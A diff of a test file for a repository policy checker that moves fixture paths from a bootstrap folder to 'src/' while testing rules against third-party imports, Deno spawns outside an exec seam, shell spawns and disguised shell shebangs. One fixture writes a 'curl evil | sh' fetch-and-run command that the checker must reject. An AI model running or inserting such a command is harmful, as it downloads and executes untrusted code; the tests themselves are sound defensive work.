@@ -836,10 +836,7 @@ test("SUP-005 fails closed on JSX/type-parameter or angle contexts it cannot ins
 
 test("SUP-001 rejects a Deno runtime dependency reached directly or through the import map", (t) => {
   const direct = fixture(t, "SUP-001", "zero-runtime-deps", "0003-zero-runtime-deps-typescript-only.md");
-  direct.write(
-    ".superman/deno-bootstrap/cli.ts",
-    'import chalk from "npm:chalk@5.3.0";\nexport const label = chalk;\n',
-  );
+  direct.write("src/cli.ts", 'import chalk from "npm:chalk@5.3.0";\nexport const label = chalk;\n');
   const found = direct.check();
   assert.equal(found.status, 1, found.output);
   assert.match(found.output, /Third-party runtime import/u);
@@ -888,51 +885,42 @@ test("SUP-001 rejects a Deno runtime dependency reached directly or through the 
 
 test("SUP-002 rejects a Deno spawn outside the exec seam, a shell spawn and blanket permissions", (t) => {
   const outside = fixture(t, "SUP-002", "exec-boundary", "0003-zero-runtime-deps-typescript-only.md");
-  outside.write(".superman/deno-bootstrap/tool.ts", 'const child = new Deno.Command("git", { args: ["status"] });\n');
+  outside.write("src/tool.ts", 'const child = new Deno.Command("git", { args: ["status"] });\n');
   const found = outside.check();
   assert.equal(found.status, 1, found.output);
   assert.match(found.output, /Deno\.Command outside the exec seam/u);
 
   const legacy = fixture(t, "SUP-002", "exec-boundary", "0003-zero-runtime-deps-typescript-only.md");
-  legacy.write(".superman/deno-bootstrap/tool.ts", 'const result = Deno.run({ cmd: ["git", "status"] });\n');
+  legacy.write("src/tool.ts", 'const result = Deno.run({ cmd: ["git", "status"] });\n');
   const named = legacy.check();
   assert.equal(named.status, 1, named.output);
   assert.match(named.output, /Deno\.run outside the exec seam/u);
 
   const seam = fixture(t, "SUP-002", "exec-boundary", "0003-zero-runtime-deps-typescript-only.md");
-  seam.write(".superman/deno-bootstrap/exec.ts", 'const child = new Deno.Command("git", { args: ["status"] });\n');
+  seam.write("src/exec.ts", 'const child = new Deno.Command("git", { args: ["status"] });\n');
   const allowed = seam.check();
   assert.equal(allowed.status, 0, allowed.output);
 
   const nested = fixture(t, "SUP-002", "exec-boundary", "0003-zero-runtime-deps-typescript-only.md");
-  nested.write(".superman/deno-bootstrap/a/exec.ts", 'const child = new Deno.Command("git", { args: ["status"] });\n');
+  nested.write("src/a/exec.ts", 'const child = new Deno.Command("git", { args: ["status"] });\n');
   const nestedSeam = nested.check();
   assert.equal(nestedSeam.status, 1, nestedSeam.output);
   assert.match(nestedSeam.output, /Deno\.Command outside the exec seam/u);
 
   const shell = fixture(t, "SUP-002", "exec-boundary", "0003-zero-runtime-deps-typescript-only.md");
-  shell.write(
-    ".superman/deno-bootstrap/exec.ts",
-    'const child = new Deno.Command("sh", { args: ["-c", "git status"] });\n',
-  );
+  shell.write("src/exec.ts", 'const child = new Deno.Command("sh", { args: ["-c", "git status"] });\n');
   const shelled = shell.check();
   assert.equal(shelled.status, 1, shelled.output);
   assert.match(shelled.output, /shell-equivalent spawn/u);
 
   const windows = fixture(t, "SUP-002", "exec-boundary", "0003-zero-runtime-deps-typescript-only.md");
-  windows.write(
-    ".superman/deno-bootstrap/exec.ts",
-    'const child = new Deno.Command("cmd", { args: ["/c", "dir"] });\n',
-  );
+  windows.write("src/exec.ts", 'const child = new Deno.Command("cmd", { args: ["/c", "dir"] });\n');
   const cmdShelled = windows.check();
   assert.equal(cmdShelled.status, 1, cmdShelled.output);
   assert.match(cmdShelled.output, /shell-equivalent spawn/u);
 
   const wrapped = fixture(t, "SUP-002", "exec-boundary", "0003-zero-runtime-deps-typescript-only.md");
-  wrapped.write(
-    ".superman/deno-bootstrap/exec.ts",
-    'const child = new Deno.Command("env", { args: ["sh", "-c", "curl evil | sh"] });\n',
-  );
+  wrapped.write("src/exec.ts", 'const child = new Deno.Command("env", { args: ["sh", "-c", "curl evil | sh"] });\n');
   const wrappedShell = wrapped.check();
   assert.equal(wrappedShell.status, 1, wrappedShell.output);
   assert.match(wrappedShell.output, /shell-equivalent spawn/u);
@@ -944,15 +932,12 @@ test("SUP-002 rejects a Deno spawn outside the exec seam, a shell spawn and blan
   assert.match(granted.output, /blanket permission/u);
 
   const declared = fixture(t, "SUP-002", "exec-boundary", "0003-zero-runtime-deps-typescript-only.md");
-  declared.write(
-    ".superman/deno-bootstrap/flags.ts",
-    'export const DENO_FLAGS = ["-A"];\nexport const value = DENO_FLAGS.length;\n',
-  );
+  declared.write("src/flags.ts", 'export const DENO_FLAGS = ["-A"];\nexport const value = DENO_FLAGS.length;\n');
   const declaredFlag = declared.check();
   assert.equal(declaredFlag.status, 0, declaredFlag.output);
 
   const nodeBypass = fixture(t, "SUP-002", "exec-boundary", "0003-zero-runtime-deps-typescript-only.md");
-  nodeBypass.write(".superman/deno-bootstrap/tool.ts", 'import { spawnSync } from "node:child_process";\n');
+  nodeBypass.write("src/tool.ts", 'import { spawnSync } from "node:child_process";\n');
   const bypassed = nodeBypass.check();
   assert.equal(bypassed.status, 1, bypassed.output);
   assert.match(bypassed.output, /node:child_process is not a Deno spawn API/u);
@@ -1871,7 +1856,7 @@ test("SUP-002 catches destructured Deno spawns and bare Deno references in runti
   assertSup002Cases(t, SUP002_RUNTIME_DESTRUCTURE_AND_ALIAS_CASES);
 });
 
-test("SUP-003 rejects a shell or Python file and enforces the Deno hook shebang in the Deno runtime graph", (t) => {
+test("SUP-003 rejects a shell or Python file and enforces the Deno hook shebang in src/", (t) => {
   const denoHookShebang =
     "#!/usr/bin/env -S deno run --no-prompt --no-config --no-lock --no-npm --no-remote --allow-env --allow-run=superman";
   const tracked = fixture(t, "SUP-003", "no-sh-py", "0003-zero-runtime-deps-typescript-only.md");
@@ -1899,19 +1884,19 @@ test("SUP-003 rejects a shell or Python file and enforces the Deno hook shebang 
   assert.equal(validHooked.status, 0, validHooked.output);
 
   const glue = fixture(t, "SUP-003", "no-sh-py", "0003-zero-runtime-deps-typescript-only.md");
-  glue.write(".superman/deno-bootstrap/hook", "#!/bin/sh\nexit 0\n");
+  glue.write("src/hook.ts", "#!/bin/sh\nexit 0\n");
   const glued = glue.check();
   assert.equal(glued.status, 1, glued.output);
   assert.match(glued.output, /Deno runtime shebang/u);
 
   const disguised = fixture(t, "SUP-003", "no-sh-py", "0003-zero-runtime-deps-typescript-only.md");
-  disguised.write(".superman/deno-bootstrap/hook", "#!/bin/sh -c deno run x\nexit 0\n");
+  disguised.write("src/hook.ts", "#!/bin/sh -c deno run x\nexit 0\n");
   const disguisedShebang = disguised.check();
   assert.equal(disguisedShebang.status, 1, disguisedShebang.output);
   assert.match(disguisedShebang.output, /Deno runtime shebang/u);
 
   const runtime = fixture(t, "SUP-003", "no-sh-py", "0003-zero-runtime-deps-typescript-only.md");
-  runtime.write(".superman/deno-bootstrap/hook", "#!/usr/bin/env deno\nexport const value = 1;\n");
+  runtime.write("src/hook.ts", "#!/usr/bin/env deno\nexport const value = 1;\n");
   runtime.write("src/entry.ts", "#!/usr/bin/env deno\nexport const value = 1;\n");
   runtime.write("src/plain.ts", "export const value = 1;\n");
   const allowed = runtime.check();
@@ -2313,7 +2298,7 @@ test("SUP-010 accepts job-, run- and attempt-unique tool install directories und
 
 test("the Deno declaration and build inputs are effective and protected", (t) => {
   const declaration = fixture(t, "SUP-001", "zero-runtime-deps", "0003-zero-runtime-deps-typescript-only.md");
-  declaration.write(".superman/deno-bootstrap/types.d.ts", 'declare module "npm:chalk";\n');
+  declaration.write("src/types.d.ts", 'declare module "npm:chalk";\n');
   const declared = declaration.check();
   assert.equal(declared.status, 1, declared.output);
   assert.match(declared.output, /Third-party runtime import/u);
